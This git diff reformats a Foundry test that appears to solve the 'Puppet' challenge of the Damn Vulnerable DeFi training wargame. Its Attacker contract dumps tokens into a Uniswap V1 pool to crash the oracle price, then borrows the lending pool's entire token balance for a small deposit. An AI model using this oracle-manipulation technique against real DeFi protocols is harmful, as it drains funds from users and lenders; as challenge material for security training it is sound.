@@ -2,7 +2,7 @@
 // Damn Vulnerable DeFi v4 (https://damnvulnerabledefi.xyz)
 pragma solidity =0.8.25;
 
-import {Test, console,console2} from "forge-std/Test.sol";
+import {Test, console, console2} from "forge-std/Test.sol";
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
 import {PuppetPool} from "../../src/puppet/PuppetPool.sol";
 import {IUniswapV1Exchange} from "../../src/puppet/IUniswapV1Exchange.sol";
@@ -92,19 +92,14 @@ contract PuppetChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_puppet() public checkSolvedByPlayer {
-        Attacker attacker = new Attacker{value:15e18}(
-            address(token),
-            address(lendingPool),
-            address(uniswapV1Exchange),
-            recovery
-        );
+        Attacker attacker =
+            new Attacker{value: 15e18}(address(token), address(lendingPool), address(uniswapV1Exchange), recovery);
         console2.log("after deloye:", vm.getNonce(player));
         token.transfer(address(attacker), PLAYER_INITIAL_TOKEN_BALANCE);
         console2.log("after transfer:", vm.getNonce(player));
         attacker.execute(POOL_INITIAL_TOKEN_BALANCE);
         console2.log("after attack:", vm.getNonce(player));
-        console2.log("attacker nonce:",vm.getNonce(address(attacker)));
-        
+        console2.log("attacker nonce:", vm.getNonce(address(attacker)));
     }
 
     // Utility function to calculate Uniswap prices
@@ -129,41 +124,33 @@ contract PuppetChallenge is Test {
     }
 }
 
-contract Attacker{
+contract Attacker {
     DamnValuableToken token;
     PuppetPool lendingPool;
     IUniswapV1Exchange uniswapV1Exchange;
     address recovery;
 
-    constructor(
-        address _token,
-        address _lendingPool,
-        address _uniswapV1Exchange,
-        address _recovery
-    ) payable {
+    constructor(address _token, address _lendingPool, address _uniswapV1Exchange, address _recovery) payable {
         token = DamnValuableToken(_token);
         lendingPool = PuppetPool(_lendingPool);
         uniswapV1Exchange = IUniswapV1Exchange(_uniswapV1Exchange);
         recovery = _recovery;
-        
-
     }
 
-    function execute(uint256 amount) external payable{
-        console2.log("TokenBalance:",token.balanceOf(address(this)));
+    function execute(uint256 amount) external payable {
+        console2.log("TokenBalance:", token.balanceOf(address(this)));
         //swap all tokens to ETH to manipulate price
-        token.approve(address(uniswapV1Exchange),1000e18);
-        uint256 ethsold = uniswapV1Exchange.tokenToEthSwapInput(1000e18,1, block.timestamp + 1 days);
-        console2.log("ETH sold:",ethsold);
+        token.approve(address(uniswapV1Exchange), 1000e18);
+        uint256 ethsold = uniswapV1Exchange.tokenToEthSwapInput(1000e18, 1, block.timestamp + 1 days);
+        console2.log("ETH sold:", ethsold);
         //calculate required deposit to borrow all tokens from lending pool
         uint256 requiredDeposit = lendingPool.calculateDepositRequired(amount);
-        console2.log("requiredDeposit: ",requiredDeposit);
+        console2.log("requiredDeposit: ", requiredDeposit);
         //borrow all tokens from lending pool to recovery address
-        lendingPool.borrow{value: requiredDeposit}(amount,recovery);
+        lendingPool.borrow{value: requiredDeposit}(amount, recovery);
     }
 
     receive() external payable {
         console2.log("Received ETH:", msg.value);
     }
-
 }
